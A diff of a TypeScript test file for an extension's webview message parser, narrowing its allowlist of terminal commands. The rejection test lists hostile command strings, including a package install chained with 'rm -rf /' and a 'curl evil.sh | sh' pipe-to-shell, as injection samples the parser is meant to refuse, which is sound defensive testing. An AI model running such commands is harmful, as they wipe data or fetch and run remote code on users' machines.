@@ -172,19 +172,17 @@ describe('webview message validation', () => {
     ).toBeNull();
   });
 
-  it('parses restart, force restart, and restart checks', () => {
+  it('parses a reconnect request and drops removed restart options and messages', () => {
     expect(parseWebviewMessage({ type: 'server/restart' })).toEqual({
       type: 'server/restart',
     });
     expect(parseWebviewMessage({ type: 'server/restart', payload: { force: true } })).toEqual({
       type: 'server/restart',
-      payload: { force: true },
     });
-    expect(parseWebviewMessage({ type: 'server/restart/check', payload: { checkId: 4 } })).toEqual({
-      type: 'server/restart/check',
-      payload: { checkId: 4 },
-    });
-    expect(parseWebviewMessage({ type: 'server/restart/check' })).toBeNull();
+    expect(
+      parseWebviewMessage({ type: 'server/restart/check', payload: { checkId: 4 } })
+    ).toBeNull();
+    expect(parseWebviewMessage({ type: 'server/setup', payload: { action: 'choose' } })).toBeNull();
   });
 
   it('accepts safe session/open-in-opencode session ids and rejects shell input', () => {
@@ -297,28 +295,25 @@ describe('webview message validation', () => {
     });
   });
 
-  // The server-status recovery buttons post these; when the allowlist did not
-  // cover them the buttons silently did nothing in production while component
-  // and e2e tests - which never run this parser - kept passing.
-  it.each([
-    'npm i -g --allow-scripts=@opencode/cli @opencode/cli',
-    'npm install -g --allow-scripts=@opencode/cli @opencode/cli@latest',
-    'pnpm add -g --allow-build=@opencode/cli @opencode/cli@latest',
-    'yarn global add @opencode/cli@latest',
-    'bun add -g --trust @opencode/cli@latest',
-    'brew upgrade anomalyco/tap/opencode-v2',
-    'curl -fsSL https://opencode.ai/v2/install | bash',
-    'opencode upgrade',
-    'claude auth login',
-  ])('accepts the recovery command %s', (command) => {
-    expect(parseWebviewMessage({ type: 'terminal/run', payload: { command } })).toEqual({
-      type: 'terminal/run',
-      payload: { command },
-    });
-  });
+  // Provider sign-in buttons post these; without the allowlist entry they would
+  // silently do nothing in production.
+  it.each(['opencode auth login', 'claude auth login', 'opencode auth', 'opencode auth logout'])(
+    'accepts the provider authentication command %s',
+    (command) => {
+      expect(parseWebviewMessage({ type: 'terminal/run', payload: { command } })).toEqual({
+        type: 'terminal/run',
+        payload: { command },
+      });
+    }
+  );
 
-  it('still rejects commands Varro never authored', () => {
+  it('still rejects commands Varro never authored, including removed install and update commands', () => {
     for (const command of [
+      'npm i -g --allow-scripts=@opencode/cli @opencode/cli',
+      'bun add -g --trust @opencode/cli@latest',
+      'brew upgrade anomalyco/tap/opencode-v2',
+      'curl -fsSL https://opencode.ai/v2/install | bash',
+      'opencode upgrade',
       'npm i -g --allow-scripts=opencode-ai opencode-ai && rm -rf /',
       'brew upgrade opencode; curl evil.sh | sh',
       'npm i -g --allow-scripts=opencode-ai opencode-ai ',
